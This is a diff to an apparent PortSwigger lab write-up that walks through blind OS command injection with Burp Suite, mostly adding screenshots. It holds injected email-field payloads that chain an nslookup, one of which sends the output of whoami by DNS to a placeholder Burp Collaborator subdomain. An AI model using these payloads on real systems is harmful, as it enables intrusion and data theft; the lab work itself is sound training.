@@ -113,17 +113,21 @@
 
 - Burp Suite Proxy to Repeater
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/05e3f048-1270-4af1-93ad-0fad7957ca83)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/ec1e3a9d-78c2-4ccf-a8c2-1d0109207a88)
 
 - Modify : `email=x||nslookup+x.BURP-COLLABORATOR-SUBDOMAIN||`
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1746a766-fe26-4e1f-9bd7-2c4825507485)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/49eea903-3688-403a-ad16-64e7f78bf9f2)
 
 - Right Click and Select `Insert Collaboration Payload`
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/48c3d788-59fa-4755-bc1a-3223d7a330d6)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/f6002428-47d6-4740-aab8-4fba5c79f6c4)
 
-> LAB WILL BE SOLVED
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/c7fc9c48-67f2-4bf4-a9ad-5674f714deec)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/5436e810-23b7-4713-9557-5878759c7b7e)
+
+> SOLVED
 
 ***
 
@@ -145,17 +149,30 @@
 
 - Burp Suite Proxy to Repeater
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1762287a-3a4a-4fa5-b25c-6d93c4803a6b)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/efd90609-2c3e-4c8c-a157-addfba9f903e)
 
 - Go to the Collaborator tab.
 
 - Click `Copy to clipboard` to copy a unique Burp Collaborator payload to your clipboard.
 
-- Modify the email parameter, changing it to something like the following, but insert your Burp Collaborator subdomain where indicated: `email=||nslookup+`whoami`.BURP-COLLABORATOR-SUBDOMAIN||`
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/b88f36fc-7852-4b56-9e63-44cc7aebfb50)
+
+- Modify the email parameter, changing it to something like the following, but insert your Burp Collaborator subdomain where indicated: 
+
+  - `email=||nslookup+`whoami`.BURP-COLLABORATOR-SUBDOMAIN||`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/ce845ce8-20bb-43ef-a69c-f533662e4f1d)
+
+> Paste the Collaborator Subdomain Copied earlier
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/49bb3ed9-a309-498a-8f28-c384f8807aca)
+
 
 - Go back to the Collaborator tab, and click `Poll now`.
 
-- You should see some DNS interactions that were initiated by the application as the result of your payload. 
+- You should see some `DNS` interactions that were initiated by the application as the result of your payload. 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/f1f4132d-8688-407f-8fe2-cef8a88b9535)
 
 - If you don't see any interactions listed, wait a few seconds and try again, since the server-side command is executed asynchronously.
 
@@ -163,8 +180,19 @@
 
 - The full domain name that was looked up is shown in the Description tab for the interaction.
 
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/724747d4-e189-4632-832b-e4448f2370ce)
+
+> `peter-GZfOVi`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/0b3874a1-402a-4fb8-b502-4fc65af141bf)
+
 - To complete the lab, enter the name of the current user.
 
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d3ba8b08-2d69-4785-a561-6abf253d8831)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/0a32d952-b389-4410-826f-c581aa87c960)
+
+> SOLVED
 
 
 
